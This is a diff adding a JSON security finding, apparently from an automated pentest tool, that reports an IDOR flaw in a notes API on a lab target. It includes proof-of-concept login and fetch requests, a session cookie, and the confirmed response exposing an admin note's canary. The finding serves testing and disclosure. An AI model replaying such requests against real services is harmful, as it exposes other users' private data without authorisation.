@@ -1,0 +1,77 @@
+{
+  "id": "20261212-153000-a1b2-006",
+  "class": "authz",
+  "title": "IDOR: GET /api/notes/<id> returns any user's note without an ownership check",
+  "severity": "high",
+  "cwe": "CWE-639",
+  "location": {
+    "file": "app/app.py",
+    "line": 226,
+    "route": "GET /api/notes/{id}"
+  },
+  "poc": {
+    "requests": [
+      {
+        "method": "POST",
+        "url": "http://zt-target:5000/login",
+        "headers": {
+          "Content-Type": [
+            "application/x-www-form-urlencoded"
+          ]
+        },
+        "body": "dXNlcm5hbWU9YXR0YWNrZXImcGFzc3dvcmQ9YXR0YWNrZXItcHc="
+      },
+      {
+        "method": "GET",
+        "url": "http://zt-target:5000/api/notes/1",
+        "headers": {
+          "Cookie": [
+            "session=eyJ1c2VyIjoiYXR0YWNrZXIifQ.ZtVq2a.q9Xc"
+          ],
+          "Accept": [
+            "application/json"
+          ]
+        }
+      }
+    ],
+    "expect": [
+      "the admin note canary appears in the response to request 2"
+    ]
+  },
+  "confirmation": {
+    "verdict": "confirmed",
+    "evidence": [
+      {
+        "kind": "canary",
+        "description": "canary planted as admin note body surfaced in the response to PoC request 1",
+        "request": {
+          "method": "GET",
+          "url": "http://zt-target:5000/api/notes/1",
+          "headers": {
+            "Cookie": [
+              "session=eyJ1c2VyIjoiYXR0YWNrZXIifQ.ZtVq2a.q9Xc"
+            ],
+            "Accept": [
+              "application/json"
+            ]
+          }
+        },
+        "response": {
+          "status": 200,
+          "headers": {
+            "Content-Type": [
+              "application/json"
+            ]
+          },
+          "body": "eyJpZCI6IDEsICJvd25lciI6ICJhZG1pbiIsICJib2R5IjogInp0LWNhbmFyeS05MWQwN2U1NWMzYWIifQ=="
+        },
+        "proxy_log_ref": "px-000083"
+      },
+      {
+        "kind": "replay",
+        "description": "reproduced on a freshly reset and re-seeded target, confirmed by the canary oracle"
+      }
+    ]
+  },
+  "specialist": "exploit-authz"
+}
